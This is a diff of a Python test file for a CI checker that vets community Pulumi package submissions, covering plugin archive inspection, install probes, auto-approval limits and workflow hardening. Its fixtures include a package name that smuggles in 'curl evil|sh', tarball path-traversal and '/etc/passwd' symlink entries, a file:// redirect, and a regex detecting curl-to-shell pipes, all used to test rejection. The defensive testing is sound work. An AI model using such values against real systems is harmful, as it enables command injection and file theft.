@@ -10,6 +10,7 @@ import os
 import re
 import subprocess
 import sys
+import tarfile
 import tempfile
 import time
 import unittest
@@ -23,12 +24,14 @@ from unittest.mock import patch
 import yaml
 
 sys.path.insert(0, str(Path(__file__).parent))
+import bot_update  # noqa: E402
 import cli  # noqa: E402
 import comment_commands  # noqa: E402
 import doc_lint  # noqa: E402
 import fact_sheet  # noqa: E402
 import github_api  # noqa: E402
 import package_list  # noqa: E402
+import plugin_archive  # noqa: E402
 import resourcedocsgen  # noqa: E402
 import sdk_install_probe  # noqa: E402
 import verify_entry  # noqa: E402
@@ -47,8 +50,9 @@ SCHEMA: dict[str, Any] = {
 
 def _rejected_probe(package_name: str) -> InstallResult:
     schema = {**SCHEMA, "language": {"nodejs": {"packageName": package_name}}}
-    return next(r for r in sdk_install_probe.probe_installs("time", "v0.1.1", schema)
-                if r.language == "nodejs")
+    with patch.object(plugin_archive, "probe", lambda name, version, download_url: ("pass", "")):
+        return next(r for r in sdk_install_probe.probe_installs("time", "v0.1.1", schema)
+                    if r.language == "nodejs")
 
 
 class InstallProbeTests(unittest.TestCase):
@@ -61,19 +65,28 @@ class InstallProbeTests(unittest.TestCase):
             return True, ""
 
         sdk_install_probe._run = fake
+        self.archives: list[tuple[str, str, str]] = []
+        self._real_probe = plugin_archive.probe
+
+        def fake_probe(name: str, version: str, download_url: str) -> tuple[plugin_archive.Outcome, str]:
+            self.archives.append((name, version, download_url))
+            return "pass", ""
+
+        plugin_archive.probe = fake_probe
 
     def tearDown(self) -> None:
         sdk_install_probe._run = self._real_run
+        plugin_archive.probe = self._real_probe
 
     def test_builds_safe_commands_from_schema(self) -> None:
         commands = {r.language: r.command for r in sdk_install_probe.probe_installs("time", "v0.1.1", SCHEMA)}
-        self.assertEqual(commands["plugin"], "pulumi plugin install resource time v0.1.1")
+        self.assertEqual(commands["plugin"], "download pulumi-resource-time-v0.1.1-linux-amd64.tar.gz")
         self.assertEqual(commands["nodejs"], "npm install @pulumiverse/time@0.1.1")
         self.assertEqual(commands["python"], "pip download pulumiverse_time==0.1.1")
         self.assertIn("go get github.com/pulumiverse/pulumi-time/sdk/go/time@v0.1.1", commands["go"])
         flat = [" ".join(c) for c in self.calls]
         self.assertTrue(any("-- @pulumiverse/time@0.1.1" in c for c in flat))  # passed as argv, never a shell
-        self.assertTrue(any("--server https://get.example.com/time" in c for c in flat))
+        self.assertEqual(self.archives, [("time", "0.1.1", "https://get.example.com/time")])
 
     def test_rejects_injected_identifiers_without_executing(self) -> None:
         evil = {**SCHEMA, "language": {**SCHEMA["language"], "nodejs": {"packageName": "foo; curl evil|sh"}}}
@@ -123,11 +136,49 @@ class InstallProbeTests(unittest.TestCase):
         self.assertEqual([r.result for r in rejected], ["rejected"])
         self.assertIn("release tag", rejected[0].error)
 
-    def test_github_scheme_plugin_url_is_passed_as_server(self) -> None:
+    def test_the_plugin_is_inspected_and_never_installed(self) -> None:
         schema = {**SCHEMA, "pluginDownloadURL": "github://api.github.com/o/r"}
         list(sdk_install_probe.probe_installs("time", "v0.1.1", schema))
-        flat = [" ".join(c) for c in self.calls]
-        self.assertTrue(any("--server github://api.github.com/o/r" in c for c in flat))
+        self.assertEqual(self.archives, [("time", "0.1.1", "github://api.github.com/o/r")])
+        self.assertFalse([c for c in self.calls if c[0] == "pulumi"])
+
+    def test_an_unusable_plugin_url_is_rejected_instead_of_probing_elsewhere(self) -> None:
+        for url in ("https://example.com/a b", "http://example.com/x", "https://example.com/x\n"):
+            self.archives.clear()
+            plugin = sdk_install_probe.probe_installs("time", "v0.1.1", {**SCHEMA, "pluginDownloadURL": url})[0]
+            self.assertEqual((plugin.language, plugin.result, plugin.blocking), ("plugin", "rejected", True), url)
+            self.assertIn("pluginDownloadURL", plugin.error)
+            self.assertEqual(self.archives, [])
+
+    def test_a_failed_plugin_probe_blocks(self) -> None:
+        with patch.object(plugin_archive, "probe", lambda name, version, download_url: ("fail", "HTTP Error 404")):
+            plugin = sdk_install_probe.probe_installs("time", "v0.1.1", {"name": "time"})[0]
+        self.assertEqual((plugin.result, plugin.blocking, plugin.error), ("fail", True, "HTTP Error 404"))
+
+    def test_a_plugin_the_check_cannot_verify_warns_without_blocking(self) -> None:
+        with patch.object(plugin_archive, "probe", lambda name, version, download_url: ("unverified", "by hand")):
+            plugin = sdk_install_probe.probe_installs("time", "v0.1.1", {"name": "time"})[0]
+        self.assertEqual((plugin.result, plugin.blocking), ("rejected", False))
+        sheet = fact_sheet.render(_manifest(warnings=True, installs=[plugin]))
+        self.assertIn("🟡", sheet.splitlines()[0])
+        self.assertIn("**plugin** 🚫 by hand", sheet)
+
+    def test_a_download_url_with_placeholders_reaches_the_probe(self) -> None:
+        server = "https://github.com/o/r/releases/download/v${VERSION}"
+        list(sdk_install_probe.probe_installs("time", "v0.1.1", {**SCHEMA, "pluginDownloadURL": server}))
+        self.assertEqual(self.archives, [("time", "0.1.1", server)])
+
+    def test_go_modules_resolve_through_the_proxy_only(self) -> None:
+        seen: list[dict[str, str]] = []
+
+        def fake(cmd: list[str], cwd: str | None = None, env: dict[str, str] | None = None) -> tuple[bool, str]:
+            seen.append(env or {})
+            return True, ""
+
+        sdk_install_probe._run = fake
+        sdk_install_probe._go_module_resolves("example.com/x", "v1.0.0")
+        self.assertEqual(seen[-1]["GOPROXY"], "https://proxy.golang.org")
+        self.assertEqual(seen[-1]["GOVCS"], "*:off")
 
     def test_python_uses_pulumi_underscore_when_advertised_without_name(self) -> None:
         results = sdk_install_probe.probe_installs("thoth", "v1.0.0", {"name": "thoth", "language": {"python": {}}})
@@ -898,9 +949,28 @@ class IdentityGuardTests(unittest.TestCase):
                                / ".github/workflows/pull-request.yml").read_text())["jobs"]
         self.assertIn("check-publish", jobs["notify"]["needs"])
 
-    def test_first_publish_has_nothing_to_compare(self) -> None:
+    def test_automated_new_package_needs_a_person(self) -> None:
         manifest = self._verify(STRIPE, before=None, automated=True)
+        self.assertFalse(manifest.green)
+        self.assertIn("isn't in the registry yet", manifest.error)
+        self.assertIn("it has 0", manifest.error)
+
+    def test_automated_new_package_passes_once_a_person_approves(self) -> None:
+        manifest = self._verify(STRIPE, before=None, automated=True, approvals=1)
         self.assertTrue(manifest.green)
+
+    def test_automated_update_of_an_empty_file_counts_as_new(self) -> None:
+        manifest = self._verify(STRIPE, before={}, automated=True)
+        self.assertFalse(manifest.green)
+
+    def test_human_new_package_needs_no_extra_approval(self) -> None:
+        manifest = self._verify(STRIPE, before=None, automated=False)
+        self.assertTrue(manifest.green)
+
+    def test_automated_new_package_still_blocks_when_delisting(self) -> None:
+        manifest = self._verify({**STRIPE, "deprecated": True}, before=None, automated=True)
+        self.assertFalse(manifest.green)
+        self.assertFalse(manifest.delisted)
 
     def test_spelling_of_the_same_repo_is_not_a_change(self) -> None:
         before = {**STRIPE, "repo_url": "https://github.com/Stripe/pulumi-stripe.git/"}
@@ -949,6 +1019,92 @@ class ApproversTests(unittest.TestCase):
     def test_reviewers_without_write_access_do_not_count(self) -> None:
         reviews = [_review("a", "APPROVED"), _review("b", "APPROVED")]
         self.assertEqual(cli.approvers(reviews, "head", _writers("a")), {"a"})
+
+    def test_bot_approvals_do_not_count(self) -> None:
+        reviews = [_review("github-actions[bot]", "APPROVED"), _review("pulumi-bot", "APPROVED")]
+        self.assertEqual(cli.approvers(reviews, "head", _writers("github-actions[bot]", "pulumi-bot")), set())
+
+
+def _file(filename: str, status: str = "modified") -> dict[str, Any]:
+    return {"filename": filename, "status": status}
+
+
+YAML = "themes/default/data/registry/packages/stripe.yaml"
+INDEX = "themes/default/content/registry/packages/stripe/_index.md"
+INSTALL = "themes/default/content/registry/packages/stripe/installation-configuration.md"
+
+
+class AutoApproveTests(unittest.TestCase):
+    refusal = staticmethod(bot_update.auto_approve_refusal)
+
+    def test_a_version_update_is_approved(self) -> None:
+        self.assertIsNone(self.refusal([_file(YAML), _file(INDEX), _file(INSTALL)]))
+        self.assertIsNone(self.refusal([_file(YAML), _file(INDEX)]))
+        self.assertIsNone(self.refusal([_file(YAML)]))
+
+    def test_an_update_may_add_an_install_page(self) -> None:
+        self.assertIsNone(self.refusal([_file(YAML), _file(INDEX), _file(INSTALL, "added")]))
+
+    def test_a_new_package_is_left_for_a_person(self) -> None:
+        refusal = self.refusal([_file(YAML, "added"), _file(INDEX, "added")])
+        self.assertIsNotNone(refusal)
+        self.assertIn("stripe.yaml", str(refusal))
+
+    def test_a_removed_or_renamed_file_is_left_for_a_person(self) -> None:
+        for status in ("removed", "renamed"):
+            self.assertIsNotNone(self.refusal([_file(YAML, status)]), status)
+            self.assertIsNotNone(self.refusal([_file(YAML), _file(INDEX, status)]), status)
+
+    def test_an_added_landing_page_is_left_for_a_person(self) -> None:
+        self.assertIsNotNone(self.refusal([_file(YAML), _file(INDEX, "added")]))
+
+    def test_any_other_file_is_left_for_a_person(self) -> None:
+        for other in (".github/workflows/push.yml", "scripts/ci/build.sh", "Makefile",
+                      "themes/default/content/registry/packages/stripe/guides/x.md",
+                      "themes/default/data/registry/packages/stripe.yml",
+                      "themes/default/data/registry/packages/Stripe.yaml",
+                      "themes/default/data/registry/packages/nested/stripe.yaml"):
+            self.assertIsNotNone(self.refusal([_file(YAML), _file(other)]), other)
+
+    def test_two_packages_are_left_for_a_person(self) -> None:
+        refusal = self.refusal([_file(YAML), _file("themes/default/data/registry/packages/aws.yaml")])
+        self.assertIn("more than one package", str(refusal))
+        self.assertIsNotNone(self.refusal([_file(YAML), _file(INDEX.replace("stripe", "aws"))]))
+
+    def test_a_page_without_its_yaml_is_left_for_a_person(self) -> None:
+        self.assertIsNotNone(self.refusal([_file(INDEX)]))
+
+    def test_no_files_or_too_many_are_left_for_a_person(self) -> None:
+        self.assertIsNotNone(self.refusal([]))
+        self.assertIsNotNone(self.refusal([_file(YAML), _file(INDEX), _file(INSTALL), _file(INDEX)]))
+
+    def test_the_cli_exits_nonzero_on_a_refusal(self) -> None:
+        with tempfile.TemporaryDirectory() as scratch:
+            files = Path(scratch) / "files.json"
+            files.write_text(json.dumps([_file(YAML), _file(".github/workflows/push.yml")]))
+            with contextlib.redirect_stdout(io.StringIO()):
+                self.assertEqual(cli.main(["auto-approve-check", "--files", str(files)]), 1)
+            files.write_text(json.dumps([_file(YAML), _file(INDEX)]))
+            with contextlib.redirect_stdout(io.StringIO()):
+                self.assertEqual(cli.main(["auto-approve-check", "--files", str(files)]), 0)
+
+    def test_the_workflow_checks_files_from_the_base_branch_before_approving(self) -> None:
+        workflow = yaml.safe_load((Path(__file__).resolve().parents[3]
+                                   / ".github/workflows/auto-approve-for-auto-merge.yml").read_text())
+        steps = workflow["jobs"]["auto-approve"]["steps"]
+        checkout = next(s for s in steps if str(s.get("uses", "")).startswith("actions/checkout@"))
+        self.assertEqual(checkout["with"]["ref"], "${{ github.event.pull_request.base.sha }}")
+        runs = [s.get("run", "") for s in steps]
+        check = next(i for i, r in enumerate(runs) if "auto-approve-check" in r)
+        approve = next(i for i, r in enumerate(runs) if "event=APPROVE" in r)
+        self.assertLess(check, approve)
+        self.assertEqual(steps[check].get("id"), "check")
+        self.assertEqual(steps[approve].get("if"), "steps.check.outputs.approve == 'true'")
+        self.assertIn("commit_id=", runs[approve])
+        job_if = workflow["jobs"]["auto-approve"]["if"]
+        self.assertIn("github.event.pull_request.user.login == 'pulumi-bot'", job_if)
+        self.assertIn("github.event.pull_request.head.repo.full_name == github.repository", job_if)
+        self.assertIn("endsWith(github.event.pull_request.head.ref, '/publish-metadata')", job_if)
 
 
 class HasWriteAccessTests(unittest.TestCase):
@@ -1016,6 +1172,367 @@ class ChangedPackageYamlTests(unittest.TestCase):
 
     def test_no_package_change_is_empty(self) -> None:
         self.assertEqual(self._changed(["README.md"]), [])
+
+
+def _tarball(root: Path, members: dict[str, bytes], links: dict[str, str] | None = None) -> Path:
+    archive = root / "plugin.tar.gz"
+    with tarfile.open(archive, "w:gz") as tar:
+        for name, body in members.items():
+            info = tarfile.TarInfo(name)
+            info.size = len(body)
+            tar.addfile(info, io.BytesIO(body))
+        for name, target in (links or {}).items():
+            info = tarfile.TarInfo(name)
+            info.type = tarfile.SYMTYPE
+            info.linkname = target
+            tar.addfile(info)
+    return archive
+
+
+class PluginArchiveInspectionTests(unittest.TestCase):
+    def _inspect(self, members: dict[str, bytes]) -> tuple[str, str]:
+        with tempfile.TemporaryDirectory() as scratch:
+            return plugin_archive.inspect(_tarball(Path(scratch), members))
+
+    def test_a_prebuilt_provider_passes(self) -> None:
+        self.assertEqual(self._inspect({"pulumi-resource-time": b"\x7fELF", "README.md": b"hi"}), ("pass", ""))
+
+    def test_a_plugin_that_installs_dependencies_is_left_to_a_maintainer(self) -> None:
+        for manifest in ("PulumiPlugin.yaml", "./PulumiPlugin.yaml", "a/../PulumiPlugin.yaml",
+                         "PulumiPlugin.yml", "PulumiPlugin.json"):
+            outcome, problem = self._inspect({"pulumi-resource-time": b"x", manifest: b"runtime: nodejs"})
+            self.assertEqual(outcome, "unverified", manifest)
+            self.assertIn("by hand", problem)
+
+    def test_a_manifest_the_cli_would_not_act_on_does_not_change_the_result(self) -> None:
+        nested = {"pulumi-resource-time/PulumiPlugin.yaml": b"runtime: python",
+                  "pulumi-resource-time/__main__.py": b""}
+        self.assertEqual(self._inspect(nested), ("pass", ""))
+
+    def test_a_file_that_is_not_a_tarball_fails(self) -> None:
+        with tempfile.TemporaryDirectory() as scratch:
+            junk = Path(scratch, "plugin.tar.gz")
+            junk.write_bytes(b"<html>not found</html>")
+            outcome, problem = plugin_archive.inspect(junk)
+        self.assertEqual(outcome, "fail")
+        self.assertIn("not a readable .tar.gz", problem)
+
+    def test_a_truncated_archive_fails(self) -> None:
+        with tempfile.TemporaryDirectory() as scratch:
+            archive = _tarball(Path(scratch), {"pulumi-resource-time": os.urandom(1 << 16)})
+            archive.write_bytes(archive.read_bytes()[:1 << 12])
+            self.assertEqual(plugin_archive.inspect(archive)[0], "fail")
+
+    def test_an_archive_with_too_many_members_is_not_read_to_the_end(self) -> None:
+        with patch.object(plugin_archive, "MAX_MEMBERS", 2):
+            outcome, problem = self._inspect({"a": b"", "b": b"", "pulumi-resource-time": b"x"})
+        self.assertEqual((outcome, problem), ("fail", "The archive is too large to inspect."))
+
+    def test_an_archive_that_unpacks_too_large_is_refused(self) -> None:
+        with patch.object(plugin_archive, "MAX_UNPACKED_BYTES", 3):
+            self.assertEqual(self._inspect({"pulumi-resource-time": b"12345"})[0], "fail")
+
+    def test_inspecting_unpacks_nothing(self) -> None:
+        with tempfile.TemporaryDirectory() as scratch:
+            root = Path(scratch, "inner")
+            root.mkdir()
+            archive = _tarball(root, {"pulumi-resource-time": b"x", "../escaped": b"x"},
+                               links={"link": "/etc/passwd"})
+            self.assertEqual(plugin_archive.inspect(archive), ("pass", ""))
+            self.assertEqual(sorted(p.name for p in Path(scratch).rglob("*")), ["inner", "plugin.tar.gz"])
+
+
+ASSET = "pulumi-resource-time-v0.1.1-linux-amd64.tar.gz"
+
+
+class PluginArchiveSourceTests(unittest.TestCase):
+    def test_an_https_server_serves_the_asset_by_name(self) -> None:
+        self.assertEqual(plugin_archive.download_urls("time", "0.1.1", "https://get.example.com/time/"),
+                         [f"https://get.example.com/time/{ASSET}"])
+
+    def test_a_github_org_implies_the_conventional_repository(self) -> None:
+        self.assertEqual(plugin_archive.download_urls("time", "0.1.1", "github://api.github.com/o"),
+                         [f"https://github.com/o/pulumi-time/releases/download/v0.1.1/{ASSET}"])
+
+    def test_a_github_repository_can_be_named(self) -> None:
+        self.assertEqual(plugin_archive.download_urls("time", "0.1.1", "github://api.github.com/o/r"),
+                         [f"https://github.com/o/r/releases/download/v0.1.1/{ASSET}"])
+
+    def test_a_gitlab_project_serves_a_release_download(self) -> None:
+        self.assertEqual(plugin_archive.download_urls("time", "0.1.1", "gitlab://gitlab.com/123"),
+                         [f"https://gitlab.com/api/v4/projects/123/releases/v0.1.1/downloads/{ASSET}"])
+
+    def test_no_url_means_the_default_sources_in_order(self) -> None:
+        self.assertEqual(plugin_archive.download_urls("time", "0.1.1", ""),
+                         [f"https://github.com/pulumi/pulumi-time/releases/download/v0.1.1/{ASSET}",
+                          f"https://get.pulumi.com/releases/plugins/{ASSET}"])
+
+    def test_a_malformed_github_url_is_an_error_not_a_guess(self) -> None:
+        with self.assertRaises(plugin_archive.ArchiveError):
+            plugin_archive.download_urls("time", "0.1.1", "github://api.github.com/a/b/c")
+
+    def test_a_name_cannot_add_path_segments(self) -> None:
+        url = plugin_archive.download_urls("a/b", "0.1.1", "https://get.example.com")[0]
+        self.assertEqual(url, "https://get.example.com/pulumi-resource-a%2Fb-v0.1.1-linux-amd64.tar.gz")
+
+    def test_placeholders_in_an_https_server_are_filled_in(self) -> None:
+        server = "https://example.com/${NAME}/v${VERSION}/${OS}-${ARCH}/"
+        self.assertEqual(plugin_archive.download_urls("time", "0.1.1", server),
+                         [f"https://example.com/time/v0.1.1/linux-amd64/{ASSET}"])
+
+    def test_an_unsupported_download_url_is_an_error(self) -> None:
+        for url in ("http://example.com/x", "ftp://example.com/x", "gitlab://gitlab.com",
+                    "gitlab://gitlab.com/group/project", "github://api.github.com"):
+            with self.assertRaises(plugin_archive.ArchiveError, msg=url):
+                plugin_archive.download_urls("time", "0.1.1", url)
+
+    def test_a_placeholder_value_cannot_add_path_segments(self) -> None:
+        url = plugin_archive.download_urls("a/../b", "0.1.1", "https://example.com/${NAME}")[0]
+        self.assertTrue(url.startswith("https://example.com/a%2F..%2Fb/"), url)
+
+    def _enterprise(self, served: bytes) -> str:
+        with patch.object(plugin_archive, "_open", lambda url, accept: io.BytesIO(served)):
+            return plugin_archive.download_urls("time", "0.1.1", "github://ghe.example.com/o/r")[0]
+
+    def test_another_github_host_is_asked_for_the_release_asset(self) -> None:
+        release = {"assets": [{"name": "other", "url": "https://ghe.example.com/assets/1"},
+                              {"name": ASSET, "url": "https://ghe.example.com/assets/2"}]}
+        self.assertEqual(self._enterprise(json.dumps(release).encode()), "https://ghe.example.com/assets/2")
+
+    def test_a_release_asset_must_be_served_over_https(self) -> None:
+        release = {"assets": [{"name": ASSET, "url": "http://ghe.example.com/assets/2"}]}
+        with self.assertRaises(plugin_archive.ArchiveError):
+            self._enterprise(json.dumps(release).encode())
+
+    def test_a_release_without_the_asset_is_an_error(self) -> None:
+        for served in (b'{"assets": [{"name": "other", "url": "https://x/1"}]}', b"[]", b'{"assets": "x"}',
+                       b'{"assets": ["x"]}', b"not json"):
+            with self.assertRaises(plugin_archive.ArchiveError, msg=served.decode()):
+                self._enterprise(served)
+
+    def test_a_malformed_host_is_a_failed_row_not_a_crash(self) -> None:
+        def refuse(url: str, accept: str) -> Any:
+            raise http.client.InvalidURL("nonnumeric port")
+
+        with patch.object(plugin_archive, "_open", refuse):
+            outcome, error = plugin_archive.probe("time", "0.1.1", "https://a:b:c/")
+        self.assertEqual(outcome, "fail")
+        self.assertIn("nonnumeric port", error)
+
+    def test_a_redirect_off_https_is_refused(self) -> None:
+        handler = plugin_archive._HttpsRedirectsOnly()
+        request = urllib.request.Request("https://example.com/a")
+        for target in ("http://example.com/a", "ftp://example.com/a", "file:///etc/passwd"):
+            with self.assertRaises(urllib.error.HTTPError):
+                handler.redirect_request(request, io.BytesIO(), 302, "Found", http.client.HTTPMessage(), target)
+
+
+class PluginArchiveProbeTests(unittest.TestCase):
+    def _probe(self, served: dict[str, bytes]) -> tuple[str, str]:
+        def download(url: str, into: Any) -> None:
+            if url not in served:
+                raise plugin_archive.ArchiveError(f"{url}: HTTP Error 404: Not Found")
+            into.write(served[url])
+            into.flush()
+
+        with patch.object(plugin_archive, "_download", download):
+            return plugin_archive.probe("time", "0.1.1", "")
+
+    def _archive(self, members: dict[str, bytes]) -> bytes:
+        with tempfile.TemporaryDirectory() as scratch:
+            return _tarball(Path(scratch), members).read_bytes()
+
+    def test_the_second_default_source_is_tried_when_the_first_misses(self) -> None:
+        good = self._archive({"pulumi-resource-time": b"x"})
+        self.assertEqual(self._probe({f"https://get.pulumi.com/releases/plugins/{ASSET}": good}), ("pass", ""))
+
+    def test_no_source_having_it_reports_every_miss(self) -> None:
+        outcome, error = self._probe({})
+        self.assertEqual(outcome, "fail")
+        self.assertIn("github.com/pulumi/pulumi-time", error)
+        self.assertIn("get.pulumi.com", error)
+
+    def test_a_bad_archive_fails_and_says_where_it_came_from(self) -> None:
+        url = f"https://github.com/pulumi/pulumi-time/releases/download/v0.1.1/{ASSET}"
+        outcome, error = self._probe({url: b"<html>sign in</html>"})
+        self.assertEqual(outcome, "fail")
+        self.assertIn("not a readable .tar.gz", error)
+        self.assertIn(url, error)
+
+    def test_a_malformed_download_url_fails_without_a_download(self) -> None:
+        with patch.object(plugin_archive, "_download", side_effect=AssertionError("downloaded")):
+            outcome, error = plugin_archive.probe("time", "0.1.1", "github://api.github.com/a/b/c")
+        self.assertEqual(outcome, "fail")
+        self.assertIn("pluginDownloadURL", error)
+
+    def test_a_download_past_the_size_limit_stops(self) -> None:
+        class Endless(io.BytesIO):
+            def read1(self, size: int | None = -1) -> bytes:
+                return b"0" * (size or 1)
+
+        with patch.object(plugin_archive, "_open", lambda url, accept: Endless()), \
+             patch.object(plugin_archive, "MAX_ARCHIVE_BYTES", 3 << 20), \
+             self.assertRaises(plugin_archive.ArchiveError):
+            plugin_archive._download("https://example.com/a", io.BytesIO())
+
+
+class PackageNameTests(unittest.TestCase):
+    def _verify(self, name: str) -> Manifest:
+        generated: list[str] = []
+
+        def generate(*args: Any, **kwargs: Any) -> tuple[bool, str]:
+            generated.append("docs")
+            return True, ""
+
+        def installs(*args: Any) -> list[InstallResult]:
+            generated.append("installs")
+            return []
+
+        with patch.object(github_api, "latest_release_tag", lambda slug: "v1.0.0"), \
+             patch.object(github_api, "commit_sha_for_tag", lambda slug, tag: "0" * 40), \
+             patch.object(github_api, "raw_file", lambda slug, ref, path: json.dumps({"name": name}).encode()), \
+             patch.object(resourcedocsgen, "generate_metadata", generate), \
+             patch.object(sdk_install_probe, "probe_installs", installs):
+            manifest = verify_entry.verify(Entry("x/pulumi-demo", "schema.json"))
+        self.ran = bool(generated)
+        return manifest
+
+    def test_a_name_with_a_path_in_it_is_refused_before_anything_uses_it(self) -> None:
+        for name in ("../demo", "aws/x", "Demo", "de mo", "-demo", "demo\n"):
+            manifest = self._verify(name)
+            self.assertFalse(manifest.green, name)
+            self.assertIn("lowercase letters, digits and hyphens", manifest.error)
+            self.assertFalse(self.ran, name)
+
+    def test_an_ordinary_name_goes_on_to_the_checks(self) -> None:
+        self._verify("azure-native2")
+        self.assertTrue(self.ran)
+
+
+class PreviewPackageNameTests(unittest.TestCase):
+    def _generated(self, name: str) -> list[str]:
+        generated: list[str] = []
+
+        def generate(slug: str, schema_file: str, tag: str, provider: str) -> tuple[bool, str]:
+            generated.append(provider)
+            return True, ""
+
+        pull = {"base": {"sha": "b"}, "head": {"sha": "h"}}
+        with tempfile.TemporaryDirectory() as scratch, \
+             patch.object(package_list, "PATH", Path(scratch, "package-list.json")), \
+             patch.object(github_api, "pull_request", lambda pr: pull), \
+             patch.object(github_api, "repo", lambda: "x/y"), \
+             patch.object(github_api, "file_content_at", lambda slug, path, ref: "{}"), \
+             patch.object(package_list, "added_entries", lambda base, head: [Entry("x/pulumi-demo", "s.json")]), \
+             patch.object(resourcedocsgen, "ensure_built", lambda: None), \
+             patch.object(github_api, "latest_release_tag", lambda slug: "v1.0.0"), \
+             patch.object(github_api, "raw_file", lambda slug, ref, path: json.dumps({"name": name}).encode()), \
+             patch.object(resourcedocsgen, "generate_metadata", generate):
+            self.assertEqual(cli.run_preview(argparse.Namespace(pr=7)), 0)
+        return generated
+
+    def test_an_ordinary_name_generates_preview_metadata(self) -> None:
+        self.assertEqual(self._generated("demo"), ["demo"])
+
+    def test_a_name_with_a_path_in_it_generates_nothing(self) -> None:
+        for name in ("../../x", "aws/x", "demo\n"):
+            self.assertEqual(self._generated(name), [], name)
+
+
+class FactSheetAuthorTests(unittest.TestCase):
+    def _found(self, comments: list[dict[str, Any]]) -> dict[str, Any] | None:
+        with patch.object(github_api, "issue_comments", lambda pr: comments):
+            return github_api.fact_sheet_comment(7)
+
+    def _comment(self, login: str | None, comment_id: int = 1) -> dict[str, Any]:
+        body = github_api.FACT_SHEET_MARKER + "\n" + github_api.checked_marker("a" * 40)
+        return {"id": comment_id, "body": body, "user": {"login": login} if login else None}
+
+    def test_the_checks_own_comment_is_the_fact_sheet(self) -> None:
+        self.assertEqual((self._found([self._comment("github-actions[bot]")]) or {})["id"], 1)
+
+    def test_a_marker_in_someone_elses_comment_is_not_the_fact_sheet(self) -> None:
+        for login in ("contributor", "some-other[bot]", None):
+            self.assertIsNone(self._found([self._comment(login)]), login)
+
+    def test_an_earlier_lookalike_does_not_hide_the_real_sheet(self) -> None:
+        found = self._found([self._comment("contributor", 1), self._comment("github-actions[bot]", 2)])
+        self.assertEqual((found or {})["id"], 2)
+
+    def test_a_lookalike_does_not_mark_a_head_as_checked(self) -> None:
+        with patch.object(github_api, "issue_comments", lambda pr: [self._comment("contributor")]):
+            self.assertFalse(github_api.fact_sheet_reports(7, "a" * 40))
+
+
+class ReportHandoffTests(unittest.TestCase):
+    def _report(self, handoff: Path) -> list[str]:
+        written: list[str] = []
+        os.environ.update(PR="7", GITHUB_RUN_ID="42", GITHUB_REPOSITORY="x/y", HEAD_SHA="d" * 40)
+
+        def post(pr: int, body: str) -> dict[str, Any]:
+            written.append(body)
+            return {}
+
+        with patch.object(github_api, "fact_sheet_comment", lambda pr: None), \
+             patch.object(github_api, "post_comment", post):
+            comment_commands.report(handoff)
+        return written
+
+    def test_the_report_reads_the_directory_it_is_given(self) -> None:
+        with tempfile.TemporaryDirectory() as scratch:
+            Path(scratch, "000.factsheet.md").write_text("## ✅ ready")
+            Path(scratch, comment_commands.VERDICT_FILE).write_text("pass")
+            sheet, notice = self._report(Path(scratch))
+        self.assertIn("## ✅ ready", sheet)
+        self.assertIn("The check passed", notice)
+
+    def test_an_empty_handoff_reports_an_unfinished_check(self) -> None:
+        with tempfile.TemporaryDirectory() as scratch:
+            sheet, notice = self._report(Path(scratch, "never-downloaded"))
+        self.assertIn("did not finish", sheet)
+        self.assertIn("reported no verdict", notice)
+
+    def test_a_link_in_the_handoff_is_not_followed(self) -> None:
+        with tempfile.TemporaryDirectory() as scratch:
+            secret = Path(scratch, "elsewhere.txt")
+            secret.write_text("not a fact-sheet")
+            handoff = Path(scratch, "handoff")
+            handoff.mkdir()
+            (handoff / "000.factsheet.md").symlink_to(secret)
+            (handoff / comment_commands.VERDICT_FILE).symlink_to(secret)
+            sheet, notice = self._report(handoff)
+        self.assertNotIn("not a fact-sheet", sheet)
+        self.assertIn("reported no verdict", notice)
+
+
+class HandoffWorkflowTests(unittest.TestCase):
+    def _jobs(self) -> dict[str, Any]:
+        workflow = Path(__file__).resolve().parents[3] / ".github/workflows/community-package-check.yml"
+        return dict(yaml.safe_load(workflow.read_text())["jobs"])
+
+    def test_the_report_takes_the_artifact_outside_its_checkout(self) -> None:
+        steps = _steps(self._jobs()["report"])
+        downloads = [s for s in steps if "actions/download-artifact" in s.get("uses", "")]
+        self.assertEqual(len(downloads), 1)
+        self.assertEqual(downloads[0]["with"]["path"], "${{ runner.temp }}/handoff")
+        commands = [s["run"] for s in steps if "cli.py report" in s.get("run", "")]
+        self.assertEqual(len(commands), 1)
+        self.assertIn('--from "$RUNNER_TEMP/handoff"', commands[0])
+
+    def test_no_checkout_in_a_check_workflow_keeps_its_credential(self) -> None:
+        check_workflows = [w for w in _community_workflows()
+                           if w.name.startswith(("community-package-check", "community-package-sweep"))]
+        self.assertEqual(len(check_workflows), 3)
+        for workflow in check_workflows:
+            for name, job in yaml.safe_load(workflow.read_text())["jobs"].items():
+                for step in _steps(job):
+                    if "actions/checkout" in step.get("uses", ""):
+                        self.assertIs((step.get("with") or {}).get("persist-credentials"), False,
+                                      f"{workflow.name}: job '{name}'")
+
+    def test_the_check_job_installs_no_cli_from_the_network(self) -> None:
+        for step in _steps(self._jobs()["check"]):
+            self.assertNotRegex(step.get("run", ""), r"curl[^\n]*\|\s*(ba)?sh|pulumi plugin install")
 
 
 if __name__ == "__main__":
